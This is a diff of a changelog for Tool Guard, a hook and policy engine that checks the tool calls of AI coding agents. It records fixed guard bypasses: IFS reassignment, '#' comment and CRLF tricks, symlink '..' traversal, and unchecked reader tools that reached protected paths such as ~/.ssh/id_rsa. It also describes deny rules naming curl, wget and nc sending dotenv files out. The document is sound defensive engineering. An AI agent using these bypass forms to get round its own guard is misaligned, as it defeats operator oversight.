-  `--yes`. A versioned checkpoint preserves the removed boundary and retained
-  hashes. `tg verify` and `tg export` reject pruned chains unless
-  `-allow-pruned` or `-checkpoint-hash` is given. Publication
-  currently requires Linux. See [Audit Pruning](docs/audit-prune.md) for limits.
-- Go API: `audit.PruneCheckpoint`, `audit.ParsePruneCheckpoint`,
-  `audit.IsPruneCheckpoint`, `audit.VerifyPrunedChainFromReader`, and
-  `audit.StreamReport.Pruned` support opt-in pruned verification.
-  `audit.VerifyChainFromReader` keeps requiring a genesis record. The change
-  is additive; code that builds `StreamReport` with positional struct literals must switch to keyed
-  fields. A trusted external checkpoint pin establishes checkpoint identity
-  only; it does not authenticate deleted records.
-- Added `secret_classify` for provider and generic secret formats. It uses
-  the pinned gitleaks keywords, capture groups, entropy limits, allowlists,
-  and stopwords. It scans 65,536 bytes by default and reports truncation.
-  It does not scan paths, decode values, join variables, or redact data.
-  The shadow secrets policy now uses this condition in place of generated
-  regex branches. Its hand-written checks remain. Generic keys have a
-  separate low-severity flag rule. The policy still blocks nothing in shadow
-  mode. Core has no redaction: `tg hook` and `tg-proxy` do not store
-  the raw tool parameters in the audit record, but the record can hold
-  values taken from them, such as an amount or a protected file path quoted
-  in a decision reason.
-- An `or` condition that does not fire now returns its branches' details,
-  joined by `; `, instead of an empty string. A `secret_classify`
-  truncation report inside an `or` now reaches the rule result.
-- Go API: `domain.Condition.SecretClassify` and `domain.SecretClassify` add
-  secret-scanning configuration. Callers using positional `Condition`
-  struct literals must switch to keyed fields.
-- Two new policies, `policies/coding_agent_secret_egress.yaml` and
-  `policies/coding_agent_context_files.yaml`. Loading the whole `policies/`
-  directory now activates them; a deployment that names policy files
-  individually does not change until it adds them. `coding_agent_secret_egress`
-  denies a call carrying a value in a known API-key or token format unless the
-  URL names a host listed in its carve-out regexes. In a shell command, one
-  listed URL anywhere in the command satisfies the carve-out. It also denies
-  a `curl`, `wget`, `nc`, `ncat`, `scp`, `sftp` or `rsync` command line that
-  names a dotenv file in one of the forms listed in the policy description. It
-  matches the listed vendor formats only. It is not a secret scanner and does
-  not detect exfiltration of data that has no known shape. The host list is
-  short and must be edited for private endpoints. `coding_agent_context_files`
-  escalates a write to an agent instruction or permission file and denies a
-  write whose content carries a known key format. It is scoped by tool group,
-  so it fires for write tools the classifier names and for a path parameter
-  the hook can canonicalise. `tg hook` now recognises the Gemini CLI and
-  Antigravity write tool names and adds canonical `file_path` / `content`
-  aliases when a caller used another spelling, so the policy now sees a write to `AGENTS.md` made under those tool names
-  and escalates it. What each harness does with an escalation is in
-  `docs/support-matrix.md`. A write tool or path
-  parameter that is neither known nor canonicalisable is still not covered;
-  `-unknown-tools-deny` is the blunt control. Neither policy is default
-  protection against exfiltration. See the limits in each file's description.
-  Activation is per policy directory, not per rule: a
-  deployment that loads the shipped `policies/` directory starts enforcing
-  both the moment it upgrades. Conformance cases cover both, including the
-  host-carve-out pair, the pre-signed S3 case and the host-boundary escapes
-  listed under Fixed.
-
-- `examples/coding-agent-guard/install.sh` now wires `tg hook` into each
-  harness through one wrapper script per harness: `hooks/claude-code-hook.sh`,
-  `hooks/codex-hook.sh` and `hooks/antigravity-cli-hook.sh`. Each wrapper
-  calls `hooks/guard-hook.sh` with the harness name. The hook loads the five
-  policies in `examples/coding-agent-guard/policies/`, writes a dated audit
-  log, and denies the writes it can read to its own files and to three harness
-  config files: `~/.claude/settings.json`, `~/.codex/hooks.json` and
-  `~/.gemini/config/hooks.json`. The example README lists the shell forms it
-  reads and the ones it does not. It does not protect other files a harness
-  reads its configuration from, such as a project `.claude/settings.json` or
-  `.claude/settings.local.json`, a project `.codex/hooks.json`,
-  `.codex/config.toml`, `~/.gemini/settings.json` or a workspace
-  `.agents/hooks.json`. Add those paths with `install.sh --protect PATH`. When
-  `tg` is
-  missing or prints no decision, the hook answers with a denial. The older
-  adapters, which called `tg evaluate` with one shell-scoped `policy.yaml`,
-  are in `hooks/legacy/` and are not installed. Two shim scripts are at the old adapter paths, so a config file written by
-  an earlier `install.sh` does not name a missing file. A shim uses the one
-  old policy file and turns the built-in protected paths off. It adds no
-  coverage to an old install: the old Claude Code config matches the `Bash`
-  tool only, the old Antigravity CLI config matches `run_command` only, and
-  Codex CLI 0.166.0 rejects the old Codex `hooks.json` layout
-  (`unknown field PreToolUse`) and loads no hook from it. That rejection was
-  seen in one interactive start on 2026-11-10. Run `install.sh` again to move
-  to the wrappers. `install.sh codex` now removes its old top-level
-  `PreToolUse` entry (`TestInstallerUpgradesAnOldCodexHooksFile`). When that
-  key holds an entry from another tool, the installer stops with exit code 1
-  and does not change the file
-  (`TestInstallerRefusesAForeignTopLevelCodexEntry`). `install.sh --protect PATH`
-  takes an absolute path and can be repeated. The installer writes the paths
-  to `~/.tool-guard/protect-paths`, one per line.
-- `examples/coding-agent-guard/verify-harnesses.sh` runs the wrappers, config
-  templates and policies of the example against the installed harnesses. It decides each result from whether a file
-  exists, not from the model's wording. It writes one `manifest.json` with the commit, the hash of the
-  `tg` binary, the hash of the wrapper, config and policy files and one record per stage. The
-  historical manifest is `docs/evidence/harness-manifest.json`, and a
-  test renders the stage table in `docs/support-matrix.md` from it. By default,
-  the script copies sign-in files into a private scratch directory outside the repository,
-  with file mode 0600. Harness writes to these copies leave the original files
-  unchanged. The script removes that directory when it exits. A run that was
-  killed leaves it until the next run. It filters session
-  identifiers, e-mail addresses and home paths out of the output it keeps.
-  `TG_VERIFY_REPEAT` sends every stage more than once, and the manifest holds
-  the count of every outcome. `make verify-harnesses` is the release run: it
-  sends every stage three times, measures every installed harness, refuses a
-  dirty working tree and fails when one of the three harnesses is not installed.
-  The release gate only accepts a manifest that measured all of them, so a
-  filtered run cannot be release evidence: `TG_VERIFY_RELEASE=1` refuses one
-  before any model call is spent (`cmd/tg/verify_harnesses_test.go`,
-  `TestVerifyHarnessesReleaseModeRefusesAFilteredRun`).
-  `make verify-harnesses-smoke` is the filtered, cheaper run for the days a
-  login or quota is missing; it says in its own output that the gate will reject
-  its manifest. When the run includes Antigravity CLI and
-  `~/.gemini/config/hooks.json` exists, the script refuses to start:
-  Antigravity CLI also applies the hooks in that file, so the run would
-  not measure the wrapper alone.
-- Claim-integrity tests. `cmd/tg/support_claims_test.go` now checks the
-  support matrix in both directions: every `verified` row must be backed by a
-  case labelled as a real-install capture at each version the row names, the
-  row must list the tools captured at each version, and every capture must
-  appear in a row. It scans `README.md`, `CHANGELOG.md`, `docs/*.md`, example
-  READMEs and the installer's own output for claims about the harness names
-  the matrix lists. `docs/support-matrix.md` states what the scan does not
-  catch.
-  `TestHookHonoursExplicitDialectFlags` covers `-dialect` override, which was
-  previously untested.
-- `tg hook -escalate-as deny` returns a policy escalation as a denial. The
-  default, `ask`, is unchanged. The Codex wrapper of the example sets `deny`.
-- `tg hook -fail-closed-groups` takes a comma-separated list of tool groups
-  (`shell`, `filesystem_writes`, `filesystem`, `network_egress`). When the
-  hook cannot evaluate a call, it denies the call if the tool is in a listed
-  group. A tool name the hook does not know is in the group `shell`.
-
-- `tg hook` speaks more than one harness dialect. `-dialect auto|claude|antigravity`
-  selects the input shape and the output contract; `auto` reads the input.
-  Antigravity CLI 1.5.3 sends a `toolCall` envelope with PascalCase argument
-  names and reads a top-level `{"decision","reason"}` object. The tool names and parameter names listed per harness in
-  `docs/support-matrix.md` come from payloads captured from real installs on
-  2026-11-09 and 2026-11-10. Every other name the hook puts in a group,
-  including the Gemini CLI names, comes from vendor documentation. No payload
-  with those names was captured.
-- A hook-level conformance corpus, `testdata/hookconformance/`, replayed by
-  `TestHookConformance` through the real hook path: stdin parsing, dialect
-  decoding, tool grouping, parameter canonicalisation, protected paths,
-  policy evaluation and decision serialisation. Cases record their harness,
-  version and capture provenance, and
-  `TestHookConformanceRealCaptureProvenance` rejects a case that claims
-  real-install provenance without naming them.
-- `docs/support-matrix.md` is the single source for a harness support claim.
-  `TestSupportMatrixMatchesCorpus` fails if it disagrees with the corpus, and
-  `TestDocsHarnessClaimsAreVerified` fails if `README.md` or `docs/*.md`
-  describes a harness as gated or supported without a verified row.
-### Changed
-
-- Tool Guard now requires Go 1.26.0 and sets the preferred toolchain to Go 1.26.12,
-  which includes the fixes for
-  [GO-2026-6809](https://pkg.go.dev/vuln/GO-2026-6809) (crypto/x509),
-  [GO-2026-6859](https://pkg.go.dev/vuln/GO-2026-6859) (net/http),
-  [GO-2026-7037](https://pkg.go.dev/vuln/GO-2026-7037) (net/http),
-  [GO-2026-7039](https://pkg.go.dev/vuln/GO-2026-7039) (mime/multipart),
-  [GO-2026-7049](https://pkg.go.dev/vuln/GO-2026-7049) (net/http),
-  [GO-2026-7051](https://pkg.go.dev/vuln/GO-2026-7051) (net/http) and
-  [GO-2026-7052](https://pkg.go.dev/vuln/GO-2026-7052) (net/http) in the standard
-  library. golang.org/x/net moves to v0.64.0, which fixes GO-2026-7051 and
-  GO-2026-7052 in its copy of the code. `govulncheck` reports no reachable
-  vulnerability on Go 1.26.12. Tool Guard also includes the golang.org/x/sys
-  v0.49.0 update from PR #51.
-- Three existing structural-validation messages now list `command_classify`: empty
-  conditions, multiple populated forms and classifiers beneath `not`.
-- CI pins govulncheck to v1.9.0 instead of `@latest`, and a new weekly
-  workflow scans `main` for newly published Go advisories.
-- The policy-protection workflow builds with Go 1.26.12, matching the other
-  workflows (it was still on 1.25.11).
-- The Kubernetes example in `docs/integration.md` uses image tag `0.8.1`.
-  The old `v0.2.0` tag does not match the published tag format, which has
-  no `v` prefix.
-- Pin the Go release toolchain and normalize binary and archive metadata.
-  CI compares every Go binary and archive from two clean builds. Tagged
-  releases also check the actual upload archives against those digests.
-  See [the rebuild procedure](docs/reproducible-builds.md) to compare an
-  independent rebuild with published checksums.
-
-### Fixed
 
 - Windows protected-path checks now use `HOME` for POSIX shell paths and
   also check native Windows path separators. Shell checks remain enabled
@@ -2390,6 +2268,127 @@ They reported the same set independently. Each fix carries a test.
   `applied_rule_results[].details`; review those logs if an agent may have
   sent a credential in a URL. A script that read the URL from this detail
   text no longer finds it there.
+
+### Fixed after a two-reviewer round
+
+Findings from a two-reviewer round on the pre-release 0.9.0 code: an Opus review that ran about
+90 PreToolUse payloads through the built binary, and a Codex review of the diff.
+They reported the same set independently. Each fix carries a test.
+
+- A search rooted at a PARENT of a denied path was allowed by the policy leaf and
+  by the operator floor: `Grep{path:"/repo"}` with `/repo/keys` denied, and the
+  shell form `grep -r secret /repo`. A scope is now matched by reachability in
+  both directions.
+- Reader tool names from other runtimes were not in the table — `view_file`,
+  `list_dir`, `search_file_content`, `mcp__<server>__read_text_file` — and
+  `view_file` had also lost the `filesystem` grouping the old hook table gave it.
+  Such a call fell into the `shell` group, carried no command parameter, and was
+  judged by nothing at all. Reader names are now recognised by table and by name
+  shape, and a shell-grouped call with no command parameter is judged by its file
+  parameters.
+- A shell call that runs in a directory the tool names (`workdir`,
+  `working_directory`, `cwd`) resolved relative targets at the session directory
+  instead, so `cat ./secret` was checked at the wrong place, and the policy leaf
+  and the floor disagreed on the same call.
+- A relative target was joined onto the working directory and cleaned before the
+  symlink check, which resolves `LINK/..` as text while the kernel follows the
+  link first: with `repo/link -> /outside/child`, `link/../secret` opens
+  `/outside/secret` and was judged at `repo/secret`. The join now keeps the raw
+  traversal, so both spellings are matched — `path_classify` and `write_classify`
+  saw the same fix.
+- `Grep`'s `pattern` was read as a path, so searching source text for the literal
+  spelling of a protected path could be denied, and a relative pattern anchored a
+  phantom target. Shell confinement also interrupted the command word and
+  `2>/dev/null`.
+- A starter policy whose scope covered network tools denied every `WebFetch`:
+  the fail-closed rule for "a read with no path" fired on a call that reads no
+  file. It now fires only for a call that could have named one.
+- The starter escalated every read under `~/.claude`, which is every memory file,
+  skill and project note. It is narrowed to the settings and hook files.
+- On a case-insensitive file system, `~/.SSH/id_rsa` opens the same file as
+  `~/.ssh/id_rsa`; the floor folded case and the policy leaf did not. Both now
+  ask the file system, and an allow-list still refuses to fold.
+- `tg protect` with an unresolvable user home wrote rules naming `/.ssh`. It now
+  fails with an explanation.
+
+- `tg lint` gains `read-classify-without-read-scope`: a `read_classify` rule
+  that no call in the policy's scope can be judged by is dead code, and the
+  author gets no other signal.
+- A bracket expression in a shell command was read as `*`, so a quoted regular
+  expression looked like a file-name pattern: `rg '[a-z-]+:$' x`, `ls '[files]'`
+  and `python3 -c "re.search(r'[a-z]+', open('f').read())"` were denied as
+  protected-path hits because the text matched `.claude` under the home
+  directory — a path the shell never expands, since the pattern is quoted. A
+  bracket expression is now read as exactly one character of the class, with its
+  own text kept as the other reading, because a pattern that matches no file
+  stays literal in the shell. `[[.k.]]`, `[[:alpha:]]`, a zsh `#` after a
+  bracket and an expansion inside a bracket are still read wide, so
+  `echo x > ~/.claude/settin[a]gs.json` and
+  `echo x > ~/.claude/settings.jso[n` are still denied. Measured over 400
+  commands taken from real sessions: protected-path denials fell from 66 to 53
+  and the `a command too large to check` bails from 8 to 3, and no command that
+  was allowed before is denied now. Pinned by `pkg/engine/protect_bracket_class_test.go`
+  and eight rows of `cmd/tg/testdata/guard_false_positive_corpus.json`.
+- A `#` was treated as the start of a comment wherever the tokenizer ended a
+  word, which is wider than bash: bash keeps a carriage return, `(` and the
+  redirection operators inside a word. So `printf -v S %s%s g uard #'` and
+  `echo a<CRLF># ; echo pwned > $S/f` reached a protected path and was allowed,
+  and the same through `echo @(#)` and `echo a >?#`. A `#` now opens a comment
+  only at the start of the command or after a space, a tab or a newline. Pinned
+  by `pkg/engine/protect_hardening_review2_test.go`.
+- An assignment to `IFS` anywhere in a command invalidated a reading taken from
+  `NAME=literal; … $NAME`: at run time the split names a different variable, so
+  `S=<safe>; A=Sy; IFS=y; printf -v $A … ; echo pwned > $S/f` wrote where the
+  check had not looked. Any `IFS=` assignment now drops that reading, and the
+  write is judged by its unresolved name. Pinned by the same file.
+- `echo pwn > [$X]` loses the expansion inside the bracket in the path matcher.
+  It is not reachable as a write: the assignment to `X` and the bare redirection
+  are caught by other parts of the floor, measured in
+  `pkg/engine/protect_dyn_bracket_test.go`.
+
+### Known limitations
+
+- `tg hook` allows an interpreter that runs a script from scratch space
+  (`bash /tmp/rel/ship.sh`). Making it ask was measured and rejected: 20.3%
+  of 14,448 distinct commands from real sessions name a file under a temp
+  directory, and almost all of those are the session's own build and test
+  scripts. The write arm of the same rule still catches what a script write
+  names, and the credential and protected-path floors still catch the named
+  targets.
+- A rotated audit archive written by a build before provenance stamping can
+  carry `"_canonical_v": "v2"` on records that hold no `schema_version`,
+  `engine_version` or `policy_set_hash`. Such a chain does not verify: the v2
+  encoder requires provenance the writer never stamped. Measured on a live
+  46,693-record archive (2026-11-12 onward) with the 0.8.2 binary and with
+  this build, identically: `first_failure_at: 1, canonical v2 trace requires
+  schema_version "v2"`. The verifier does not re-read those records as v1,
+  because doing so would let someone strip provenance from a genuine v2
+  record and still verify. That range of history stands as a documented
+  waiver, not as a passing chain.
+- Upgrading across canonical `v3` is verifier-first: upgrade the verifier, or
+  rotate the audit log at the upgrade. A 0.8 verifier refuses a v3 record
+  (`unsupported canonical trace version "v3"`); this build verifies v1, v2
+  and v3, and a chain that moves v1 → v2 → v3 inside one file verifies
+  (measured in `pkg/audit/chain_versions_test.go`).
+- When `tg hook` loads no policy at all (a missing or empty policy
+  directory) it prints a warning on stderr, exits 0, and decides as for an
+  internal error. With no fail flag that is the 0.9.0 default: deny for the
+  groups `shell`, `filesystem_writes` and `network_egress`, allow for the
+  rest. With explicit lists, the lists decide, and they are asymmetric: with
+  `-fail-closed-tools bash,powershell,write,edit,notebookedit
+  -fail-closed-groups shell,filesystem_writes,network_egress`, a call to `bash`
+  was denied and a call to `Read` was allowed. Measured 2026-12-06 against a
+  pre-release 0.9.0 binary. Changing the shipped list is a wiring change, which means
+  re-measuring the harness evidence, so the list is unchanged here and the plugin
+  in `examples/coding-agent-guard/opencode/` raises on its own instead. Setting
+  `-fail-closed` is how an operator says an unanswered call must not become an
+  approval.
+- Two quoted shapes are still read as file-name patterns and interrupt:
+  `tr '[:alpha:]' '[:digit:]' < f`, and a pattern that holds quotes inside a
+  bracket, `rg -o "model[\"']?[:=] ?[\"']?gpt-[a-z0-9.-]+" review.log`. Both come
+  from reading a word's text without tracking quotes, and that quote-blind
+  reading is what catches a path written inside a string that another program
+  executes. The interruption stays, rather than the reader learning quoting.
 
 ## [0.8.1] — 2026-10-17
 
